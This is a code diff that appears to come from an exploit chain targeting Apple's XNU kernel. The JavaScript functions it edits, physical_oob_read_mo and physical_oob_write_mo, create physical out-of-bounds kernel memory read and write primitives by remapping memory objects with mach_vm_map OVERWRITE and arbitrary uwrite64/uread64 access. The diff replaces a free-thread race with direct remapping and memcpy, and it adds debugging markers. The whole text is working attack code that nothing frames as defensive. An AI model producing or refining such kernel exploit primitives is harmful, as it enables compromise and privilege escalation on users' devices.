@@ -423,6 +423,7 @@
   let MACH_VM_READ = func_resolve("mach_vm_read");
   let MACH_VM_COPY = func_resolve("mach_vm_copy");
   uwrite64(_marker_surface + 0x3F38n, MACH_VM_COPY); // DIAG: MACH_VM_COPY resolved address
+  uwrite64(_marker_surface + 0x3F40n, MACH_VM_READ_OVERWRITE); // DIAG: resolved address
   let MMAP = func_resolve("mmap");
   let MLOCK = func_resolve("mlock");
   let MUNLOCK = func_resolve("munlock");
@@ -769,23 +770,20 @@
   let highiest_success_idx = 0n;
   let success_read_count = 0n;
   function physical_oob_read_mo(mo, mo_offset, size, offset, buffer) {
-    uwrite64(target_object_sync_ptr, mo);
-    uwrite64(target_object_offset_sync_ptr, mo_offset);
     uwrite64(buffer, random_marker);
     let read_race_succeeded = false;
 
-    uwrite64(race_sync_ptr, 1n);
-    uwrite64(_marker_surface + 0x3F18n, 0x444d523000000000n); // "DMR0" - before wait
-    cmp8_wait_for_change(race_sync_ptr, 1);
-    // Free thread did mach_vm_map(OVERWRITE) - free_target now remapped
-    uwrite64(_marker_surface + 0x3F18n, 0x444d523100000000n); // "DMR1" - free thread done
-
-    // Read from free_target (same VA as pc_address, now remapped by free thread)
-    // After OVERWRITE, kernel replaces the mapping - TLB should be coherent
-    let read_addr = free_target + 0x3f00n + offset;
-    for (let i = 0n; i < size; i += 8n) {
-      uwrite64(buffer + i, uread64(read_addr + i));
+    // Main thread does OVERWRITE directly — kernel invalidates TLB before returning (ARM64 ERET guarantee)
+    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, mo, mo_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+    if (kr != KERN_SUCCESS) {
+      uwrite64(_marker_surface + 0x3F28n, kr);
+      return 1n;
     }
+    uwrite64(_marker_surface + 0x3F18n, 0x444d523100000000n); // "DMR1" - overwrite done
+
+    // memcpy from remapped address — TLB is correct since main thread did the mapping
+    let read_addr = pc_address + 0x3f00n + offset;
+    memcpy(buffer, read_addr, size);
     uwrite64(_marker_surface + 0x3F18n, 0x444d523200000000n); // "DMR2" - read complete
 
     // Restore local mapping
@@ -802,7 +800,6 @@
       read_race_succeeded = true;
       highiest_success_idx = 1n;
     }
-    uwrite64(target_object_sync_ptr, 0n);
     if (read_race_succeeded == false) {
       return 1n;
     }
@@ -817,15 +814,12 @@
     }
   }
   function physical_oob_write_mo(mo, mo_offset, size, offset, buffer) {
-    uwrite64(target_object_sync_ptr, mo);
-    uwrite64(target_object_offset_sync_ptr, mo_offset);
-    uwrite64(race_sync_ptr, 1n);
-    cmp8_wait_for_change(race_sync_ptr, 1);
-    uwrite64(_marker_surface + 0x3F18n, 0x444d573100000000n); // "DMW1" - free thread done
+    // Main thread does OVERWRITE directly — same as read path
+    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, mo, mo_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+    uwrite64(_marker_surface + 0x3F18n, 0x444d573100000000n); // "DMW1" - overwrite done
 
-    // Use mach_vm_write for kernel-side write — bypasses user-space TLB issues
     let write_addr = pc_address + 0x3f00n + offset;
-    kr = mach_vm_write(mach_task_self(), write_addr, buffer, size);
+    memcpy(write_addr, buffer, size);
     uwrite64(_marker_surface + 0x3F18n, 0x444d573200000000n); // "DMW2" - after kernel write
 
     kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
@@ -833,7 +827,6 @@
       LOG("[-] mach_vm_map restore failed!!!");
       exit(0n);
     }
-    uwrite64(target_object_sync_ptr, 0n);
     return;
   }
   let control_socket = 0n;
